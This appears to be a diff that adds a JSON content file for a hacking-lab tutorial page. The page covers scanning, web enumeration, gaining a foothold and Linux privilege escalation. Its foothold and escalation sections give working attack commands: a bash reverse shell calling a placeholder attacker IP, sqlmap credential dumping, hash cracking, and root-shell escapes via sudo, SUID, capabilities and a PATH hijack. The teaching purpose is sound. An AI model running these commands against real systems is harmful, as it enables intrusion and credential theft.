@@ -1,0 +1,165 @@
+{
+  "intro": "The attack path for every box is the same loop: find the ports, interrogate each service, get a foothold as some user, then escalate to root. This page walks that loop in order. Each phase explains the step, then the tools you use for it — what the tool is for, a basic command, and one intermediate move once you are comfortable. Replace TARGET with the box IP and YOUR_KALI_IP with your Kali address (ip -4 addr show eth0). In this lab always scan with nmap -sT.",
+  "phases": [
+    {
+      "id": "recon",
+      "num": "1",
+      "title": "Recon — find what is there",
+      "goal": "You cannot attack what you have not found. Map the hosts and every open port before touching anything.",
+      "steps": [
+        "Sweep the subnet to see which box IPs are alive.",
+        "Scan all 65535 TCP ports on the target — services hide on odd ports (8080, 8000, 9000), not just 80.",
+        "Re-scan only the open ports with version + default-script detection to learn what each service actually is."
+      ],
+      "tools": [
+        {
+          "name": "nmap",
+          "what": "The port scanner. It tells you which services are listening and, with -sVC, their versions and basic info.",
+          "basic": "nmap -sT -p- --min-rate 2000 TARGET",
+          "basicNote": "-sT = TCP connect scan (required in this WSL lab; the default SYN scan mis-reports ports). -p- = all ports. --min-rate speeds it up.",
+          "inter": "nmap -sT -sVC -p22,80,8080 TARGET",
+          "interNote": "Feed it just the ports the first scan found. -sV identifies versions, -sC runs safe discovery scripts (titles, robots.txt, headers). This is where leads like a disallowed /staff-handover/ show up."
+        }
+      ]
+    },
+    {
+      "id": "web-enum",
+      "num": "2",
+      "title": "Web enumeration — interrogate the website",
+      "goal": "If an HTTP port is open it is usually the way in. Read everything the app is willing to tell you, then look for pages and parameters it did not mean to expose.",
+      "steps": [
+        "Fingerprint the stack and read the response headers and the HTML source (comments leak secrets).",
+        "Always read robots.txt — the paths it hides are the paths worth visiting.",
+        "Brute-force hidden files and directories with a wordlist.",
+        "When a page takes a parameter (?q=, a form field), that input is your attack surface for the next phase."
+      ],
+      "tools": [
+        {
+          "name": "curl",
+          "what": "Fetches URLs from the command line. Your scalpel for reading exactly one thing and seeing the raw response.",
+          "basic": "curl -s http://TARGET/robots.txt",
+          "basicNote": "-s = silent (no progress bar). Also try curl -sI http://TARGET/ to see only the headers (Server, framework hints).",
+          "inter": "curl -s 'http://TARGET/search?q=test'",
+          "interNote": "Hit a parameter directly and watch how the page changes. curl --data-urlencode 'host=x' sends POST form data safely when a value contains spaces or shell characters."
+        },
+        {
+          "name": "whatweb",
+          "what": "Fingerprints the web technology — server, framework, CMS, versions — in one shot.",
+          "basic": "whatweb http://TARGET",
+          "basicNote": "A quick read of what you are dealing with before you dig in.",
+          "inter": "whatweb -a 3 http://TARGET",
+          "interNote": "-a 3 is a more aggressive scan that reports more plugins and version detail."
+        },
+        {
+          "name": "gobuster",
+          "what": "Brute-forces hidden web paths by requesting each word in a list and reporting what exists.",
+          "basic": "gobuster dir -u http://TARGET -w /usr/share/wordlists/dirb/common.txt",
+          "basicNote": "dir mode walks a wordlist against the URL. common.txt ships with Kali.",
+          "inter": "gobuster dir -u http://TARGET -w /usr/share/wordlists/dirb/common.txt -x php,txt,html -b 403,404 -t 30",
+          "interNote": "-x adds file extensions to each word (finds config.php, notes.txt). -b hides boring status codes. -t raises the thread count for speed."
+        },
+        {
+          "name": "ffuf",
+          "what": "A fast fuzzer. Put FUZZ anywhere in a request — path, parameter name, or value — and it swaps in each wordlist entry.",
+          "basic": "ffuf -u http://TARGET/FUZZ -w /usr/share/wordlists/dirb/common.txt",
+          "basicNote": "Same idea as gobuster for directories, but FUZZ can go anywhere.",
+          "inter": "ffuf -u 'http://TARGET/search?FUZZ=test' -w params.txt -fc 404",
+          "interNote": "Here FUZZ fuzzes the parameter NAME to discover hidden inputs. -fc 404 filters out not-found responses; -fs filters by size so only interesting pages remain."
+        }
+      ]
+    },
+    {
+      "id": "foothold",
+      "num": "3",
+      "title": "Foothold — turn a weakness into access",
+      "goal": "Exploit one finding to run code or log in as some user. This earns user.txt. The weakness is almost always untrusted input (you) reaching something trusted (a shell, a SQL query, the filesystem).",
+      "steps": [
+        "Pick the one lead you found and follow it to the end: a form that runs a command, a search that talks to the database, an upload that accepts the wrong file.",
+        "Confirm the bug with a harmless probe before weaponising it (a lone single quote for SQLi; 127.0.0.1; id for command injection).",
+        "Extract or crack any credentials you find and reuse them over SSH — passwords are reused on purpose here.",
+        "Upgrade an awkward one-shot exploit into an interactive reverse shell."
+      ],
+      "tools": [
+        {
+          "name": "sqlmap",
+          "what": "Automates SQL injection: detects it, works out the database, and dumps tables for you.",
+          "basic": "sqlmap -u 'http://TARGET/search?q=1' --batch --dbms=sqlite",
+          "basicNote": "--batch accepts the default answer to every prompt. The lab boxes use SQLite, so --dbms=sqlite tells sqlmap exactly what to test — without it, it may wrongly decide the parameter is not injectable.",
+          "inter": "sqlmap -u 'http://TARGET/search?q=1' --batch --dbms=sqlite -T staff --dump",
+          "interNote": "Once injectable, -T names a table and --dump pulls every row. Use --tables first to list them, then --dump the one with credentials. The hashes you recover go to the cracker next."
+        },
+        {
+          "name": "john / hashcat",
+          "what": "Password crackers. They hash every word in a list and compare it to the hash you recovered, revealing the plaintext.",
+          "basic": "john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt",
+          "basicNote": "rockyou.txt is Kali's standard wordlist (gunzip it once: gunzip /usr/share/wordlists/rockyou.txt.gz). hashcat -m 0 hashes.txt rockyou.txt does the same job on the GPU.",
+          "inter": "ssh2john key > key.hash && john --wordlist=/usr/share/wordlists/rockyou.txt key.hash",
+          "interNote": "The *2john helpers convert other formats (encrypted SSH keys, zip, pdf) into hashes John understands. john --show key.hash reprints a password you already cracked."
+        },
+        {
+          "name": "ssh",
+          "what": "Logs you into the box once you have a credential — the cleanest kind of foothold.",
+          "basic": "ssh user@TARGET",
+          "basicNote": "Try a cracked password everywhere: the web login, SSH, su to another user.",
+          "inter": "ssh -i deploy_key deploy@TARGET",
+          "interNote": "-i uses a private key you stole instead of a password. chmod 600 the key first or SSH refuses it; if it is encrypted, crack the passphrase with ssh2john + john."
+        },
+        {
+          "name": "nc (netcat) + reverse shell",
+          "what": "A one-shot exploit (command injection, a webshell) is clumsy. A reverse shell makes the target connect back to a listener on Kali for a real interactive shell.",
+          "basic": "nc -lvnp 4444",
+          "basicNote": "Run this on Kali first — it waits for the target to connect. -l listen, -v verbose, -n no DNS, -p port.",
+          "inter": "bash -c 'bash -i >& /dev/tcp/YOUR_KALI_IP/4444 0>&1'",
+          "interNote": "This is the payload you inject into the target. Then stabilise the shell: python3 -c 'import pty;pty.spawn(\"/bin/bash\")'. Find YOUR_KALI_IP with ip -4 addr show eth0."
+        }
+      ]
+    },
+    {
+      "id": "privesc",
+      "num": "4",
+      "title": "Privilege escalation — become root",
+      "goal": "You have a user shell. Now look again from the inside and abuse one misconfiguration to reach root. This earns root.txt. Run the checklist top to bottom; understand each finding rather than guessing.",
+      "steps": [
+        "Ask what you can run as root with sudo -l — almost any allowed binary can be turned into a root shell (check GTFOBins).",
+        "List SUID binaries — a program that runs as its owner (often root) regardless of who starts it.",
+        "Check file capabilities — slices of root power granted to a single binary (cap_setuid on an interpreter is game over).",
+        "Look for scheduled jobs (cron) and scripts run by root that you can edit, and for root programs that call a command by name so you can hijack PATH."
+      ],
+      "tools": [
+        {
+          "name": "sudo -l",
+          "what": "Lists the commands your user may run as another user (usually root), with or without a password.",
+          "basic": "sudo -l",
+          "basicNote": "If it lists a binary, look its name up on GTFOBins (https://gtfobins.github.io/) for the exact escape sequence.",
+          "inter": "sudo find . -exec /bin/sh \\; -quit",
+          "interNote": "Example GTFOBins escape: find is allowed to run as root, and find's -exec runs any command — so it spawns a root shell. Each binary has its own trick on the site."
+        },
+        {
+          "name": "find (SUID hunt)",
+          "what": "Finds files with the SUID bit, which run with their owner's privileges. A SUID binary owned by root that can run other code is a path to root.",
+          "basic": "find / -perm -4000 -type f 2>/dev/null",
+          "basicNote": "-perm -4000 matches the SUID bit; 2>/dev/null hides the permission-denied noise. Compare the results against GTFOBins.",
+          "inter": "env /bin/sh -p",
+          "interNote": "Example: if env is SUID root, GTFOBins says env runs a program for you — /bin/sh -p keeps the elevated privileges (-p stops the shell from dropping them)."
+        },
+        {
+          "name": "getcap",
+          "what": "Lists Linux capabilities on files — narrow root powers attached to one binary without full SUID.",
+          "basic": "getcap -r / 2>/dev/null",
+          "basicNote": "-r recurses from /. Watch for cap_setuid on an interpreter like python.",
+          "inter": "/path/python3 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+          "interNote": "cap_setuid lets the binary change its UID to 0, so you call setuid(0) then launch a shell — now running as root."
+        },
+        {
+          "name": "cron + PATH hijack",
+          "what": "Root often runs scripts on a timer, or calls helper commands by name. If you can edit the script, or put a fake command earlier in PATH, your code runs as root.",
+          "basic": "cat /etc/crontab; ls -la /etc/cron.d",
+          "basicNote": "Look for a job running as root on a script you can write to (check ownership and group with ls -l).",
+          "inter": "cd /tmp; printf '#!/bin/sh\\ncp /bin/bash /tmp/rb; chmod 4755 /tmp/rb\\n' > tar; chmod +x tar; PATH=/tmp:$PATH /usr/local/bin/vuln-suid; /tmp/rb -p",
+          "interNote": "If a root SUID program calls tar without a full path, drop your own tar first in PATH. It makes a SUID copy of bash; /tmp/rb -p then gives a root shell."
+        }
+      ]
+    }
+  ],
+  "closing": "Stuck? You have almost always missed something in enumeration, not failed at the exploit. Go back a phase and look harder. The Learning Path tab teaches each concept in depth; each box card has a Toolkit with these commands pre-filled with the live IP, progressive hints, and a full walkthrough."
+}
